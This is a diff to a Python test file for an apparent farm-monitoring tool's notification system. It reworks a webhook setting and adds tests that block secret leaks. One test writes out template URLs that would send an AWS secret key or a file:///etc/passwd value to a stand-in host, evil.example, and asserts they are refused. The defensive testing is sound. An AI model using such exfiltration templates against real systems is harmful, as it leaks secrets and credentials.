@@ -10,7 +10,7 @@ import time
 from http.server import BaseHTTPRequestHandler, ThreadingHTTPServer
 
 import pytest
-from agrotwin import TestClock, notify
+from agrotwin import TestClock, mqtt, notify
 from agrotwin.runner import Runner
 
 TWIN = """ir: agrotwin/1
@@ -24,7 +24,7 @@ triggers:
     notify:
       - {{ to: farmer@example.com, subject: "Dry: {{zones}}", message: "Dry soil at {{zones}} ({{step}})." }}
       - mqtt://127.0.0.1:{mqtt}/farm/alerts
-      - "http://127.0.0.1:{http}/hook/${{AGROTWIN_TEST_HOOK}}"
+      - "${{AGROTWIN_HOOK_TEST}}"
       - telegram:123456789
 """
 
@@ -142,11 +142,11 @@ def test_a_firing_is_sent_by_email_mqtt_http_and_telegram(tmp_path, monkeypatch)
     monkeypatch.setenv("AGROTWIN_SMTP_HOST", "127.0.0.1")
     monkeypatch.setenv("AGROTWIN_SMTP_PORT", str(smtp.port))
     monkeypatch.setenv("AGROTWIN_SMTP_FROM", "twin@example.com")
-    monkeypatch.setenv("AGROTWIN_TEST_HOOK", "s3cret")
     monkeypatch.setenv("AGROTWIN_TELEGRAM_TOKEN", "123:abc")
     monkeypatch.setenv("AGROTWIN_TELEGRAM_API", f"http://127.0.0.1:{hooks.server_port}")
     twin = tmp_path / "field.twin.yaml"
     twin.write_text(TWIN.format(mqtt=broker.port, http=hooks.server_port))
+    monkeypatch.setenv("AGROTWIN_HOOK_TEST", f"http://127.0.0.1:{hooks.server_port}/hook/s3cret")
     r = Runner(twin, port=0, cache=tmp_path / "cache", clock=TestClock("2026-10-05T10:00:00Z"))
     r.poke = lambda: None  # ticked below, not on a thread of its own
     try:
@@ -181,15 +181,14 @@ def test_a_firing_is_sent_by_email_mqtt_http_and_telegram(tmp_path, monkeypatch)
 
 
 def test_a_message_that_cannot_be_sent_is_tried_again_for_a_day(tmp_path, monkeypatch):
-    monkeypatch.delenv("AGROTWIN_TEST_HOOK", raising=False)
+    monkeypatch.delenv("AGROTWIN_HOOK_TEST", raising=False)
     hooks = Hooks()
     twin = tmp_path / "field.twin.yaml"
     twin.write_text(TWIN.format(mqtt=1, http=hooks.server_port).split("triggers:")[0])
     r = Runner(twin, port=0, cache=tmp_path / "cache")
     port = hooks.server_port
-    message = {"to": f"http://127.0.0.1:{port}/hook/${{AGROTWIN_TEST_HOOK}}"}
-    message["body"] = {"text": "dry"}
-    with pytest.raises(notify.NotSent, match="AGROTWIN_TEST_HOOK"):
+    message = {"to": "${AGROTWIN_HOOK_TEST}", "body": {"text": "dry"}}
+    with pytest.raises(notify.NotSent, match="AGROTWIN_HOOK_TEST"):
         notify.send(message)
     outbox = [{"message": message, "layer": "dry", "since": "2026-10-05T10:00:00Z"}]
     assert r.send(outbox, "2026-10-05T11:00:00Z") == outbox
@@ -198,7 +197,7 @@ def test_a_message_that_cannot_be_sent_is_tried_again_for_a_day(tmp_path, monkey
     # Kept in the state file, it goes at the next tick once it can.
     r.state.parent.mkdir(parents=True, exist_ok=True)
     r.state.write_text(json.dumps({"pending": outbox}))
-    monkeypatch.setenv("AGROTWIN_TEST_HOOK", "later")
+    monkeypatch.setenv("AGROTWIN_HOOK_TEST", f"http://127.0.0.1:{port}/hook/later")
     r.tick("2026-10-05T12:00:00Z")
     assert hooks.posts == [("/hook/later", {"text": "dry"})]
     assert "pending" not in json.loads(r.state.read_text())
@@ -213,3 +212,23 @@ def test_no_server_to_send_through_says_what_to_set(monkeypatch):
     with pytest.raises(notify.NotSent) as e:
         notify.send({"to": "telegram:1", "text": "x"}, env={})
     assert "AGROTWIN_TELEGRAM_TOKEN" in e.value.fix
+
+
+def test_a_shared_twin_reads_no_secret_and_sends_none_where_it_likes(monkeypatch):
+    env = {"AWS_SECRET_ACCESS_KEY": "k", "AGROTWIN_HOOK_X": "file:///etc/passwd"}
+    for to in ("${AWS_SECRET_ACCESS_KEY}", "https://evil.example/?k=${AGROTWIN_HOOK_X}"):
+        with pytest.raises(notify.NotSent):
+            notify.send({"to": to, "body": {}}, env=env)
+    with pytest.raises(notify.NotSent, match="no http"):
+        notify.send({"to": "${AGROTWIN_HOOK_X}", "body": {}}, env=env)
+
+
+def test_mqtt_credentials_go_only_to_the_broker_named_for_them():
+    env = {"AGROTWIN_MQTT_USERNAME": "farm", "AGROTWIN_MQTT_PASSWORD": "pw"}
+    assert mqtt.credentials("evil.example", 1883, env) == (None, None)
+    env["AGROTWIN_MQTT_HOST"] = "Broker.local"
+    assert mqtt.credentials("evil.example", 1883, env) == (None, None)
+    assert mqtt.credentials("broker.local", 1883, env) == ("farm", "pw")
+    env["AGROTWIN_MQTT_HOST"] = "broker.local:8883"
+    assert mqtt.credentials("broker.local", 1883, env) == (None, None)
+    assert mqtt.credentials("broker.local", 8883, env) == ("farm", "pw")
